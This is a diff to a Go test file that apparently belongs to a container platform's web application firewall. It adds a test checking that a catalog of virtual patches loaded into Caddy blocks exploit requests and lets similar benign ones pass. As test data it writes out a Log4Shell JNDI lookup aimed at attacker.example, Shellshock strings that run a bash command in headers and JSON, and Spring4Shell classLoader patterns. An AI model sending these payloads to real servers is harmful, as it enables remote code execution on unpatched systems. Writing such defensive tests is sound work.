@@ -10,11 +10,13 @@ package app
 import (
 	"encoding/binary"
 	"net/http"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
 
 	"github.com/footprintai/containarium/internal/caddytest"
+	"github.com/footprintai/containarium/internal/waf/vpatch"
 )
 
 const jsonLookup = `{"name":"${jndi:ldap://attacker.example/a}"}`
@@ -38,6 +40,76 @@ func wideBody(s string, width int, bigEndian, bom bool) string {
 		b = append(b, unit...)
 	}
 	return string(b)
+}
+
+// rawRequest is one request with a path and extra header lines, and a body
+// when contentType is set.
+func rawRequest(host, method, path string, headers []string, contentType, body string) []string {
+	head := method + " " + path + " HTTP/1.1\r\nHost: " + host + "\r\nAccept: */*\r\nConnection: close\r\n"
+	for _, h := range headers {
+		head += h + "\r\n"
+	}
+	if contentType != "" {
+		head += "Content-Type: " + contentType + "\r\nContent-Length: " + strconv.Itoa(len(body)) + "\r\n"
+	}
+	return []string{head + "\r\n" + body}
+}
+
+// Every catalog entry on one host (#4116): Caddy loads the one handler that
+// holds all their rules, each blocks its exploit, and ordinary requests that
+// look like them pass.
+func TestWAFRealCaddy_VirtualPatchCatalog(t *testing.T) {
+	const host = "catalog.waf.test"
+	c := caddytest.Start(t, "WAF_CADDY_BIN", host)
+	ip, port, hits := caddytest.Backend(t)
+
+	var patches []IngressPatch
+	for i, cve := range vpatch.CVEs() {
+		patches = append(patches, IngressPatch{ID: "p" + strconv.Itoa(i), CVE: cve, ExpiresAt: patchEpoch.Add(time.Hour)})
+	}
+	if len(patches) < 3 {
+		t.Fatalf("catalog has %d entries, want at least 3", len(patches))
+	}
+	src := &patchedWAF{staticWAF: staticWAF{def: RouteWAF{Tenant: "acme"}}, block: true,
+		patches: map[string][]IngressPatch{host: patches}}
+	p := NewProxyManager(c.AdminURL, "waf.test").OfferWAF()
+	p.SetIngressWAFSource(src)
+	now := patchEpoch
+	withClock(p, &now)
+	if err := NewRouteSyncJob(nil, p, 0).syncHTTPRoutes([]*RouteRecord{dbRoute(host, ip, port, RouteProtocolHTTP)}); err != nil {
+		t.Fatalf("sync: %v", err)
+	}
+	if o, ok := patchOutcomeFor(t, p, host); !ok || !o.Applied || len(o.IDs) != len(patches) {
+		t.Fatalf("patches not applied: %+v (reported %v)", o, ok)
+	}
+
+	const shellshock = "() { :;}; /bin/bash -c 'id'"
+	const springPattern = "class.module.classLoader.resources.context.parent.pipeline.first.pattern"
+	multipart := strings.ReplaceAll("--XX\nContent-Disposition: form-data; name=\""+springPattern+"\"\n\nx\n--XX--\n", "\n", "\r\n")
+	for _, e := range []struct {
+		name  string
+		req   []string
+		block bool
+	}{
+		{"Log4Shell", caddytest.Log4Shell(t, host), true},
+		{"Shellshock in the user agent", rawRequest(host, "GET", "/cgi-bin/status", []string{"User-Agent: " + shellshock}, "", ""), true},
+		{"Shellshock in a cookie", rawRequest(host, "GET", "/cgi-bin/status", []string{"Cookie: session=" + shellshock}, "", ""), true},
+		{"Shellshock in a JSON value", rawRequest(host, "POST", "/cgi-bin/api", nil, "application/json", `{"x":"`+shellshock+`"}`), true},
+		{"Spring4Shell in the query", rawRequest(host, "GET", "/app?"+springPattern+"=x", nil, "", ""), true},
+		{"Spring4Shell in a form", rawRequest(host, "POST", "/app", nil, "application/x-www-form-urlencoded", "_"+springPattern+"=x"), true},
+		{"Spring4Shell in a multipart field", rawRequest(host, "POST", "/app", nil, "multipart/form-data; boundary=XX", multipart), true},
+		{"browser user agent", rawRequest(host, "GET", "/", []string{"User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko)"}, "", ""), false},
+		{"named shell function in a header", rawRequest(host, "GET", "/", []string{"X-Note: f() { :; }"}, "", ""), false},
+		{"JavaScript in a JSON body", rawRequest(host, "POST", "/api", nil, "application/json", `{"code":"const f = () => { return 1; }"}`), false},
+		{"parameters named class", rawRequest(host, "GET", "/app?class=premium&className=Foo&user.address.city=x", nil, "", ""), false},
+		{"exploit text as a value", rawRequest(host, "GET", "/search?q="+springPattern, nil, "", ""), false},
+	} {
+		if e.block {
+			c.Expect(t, hits, e.name, host, e.req, http.StatusForbidden, false)
+		} else {
+			c.Expect(t, hits, e.name, host, e.req, http.StatusOK, true)
+		}
+	}
 }
 
 func TestWAFRealCaddy_VirtualPatch(t *testing.T) {
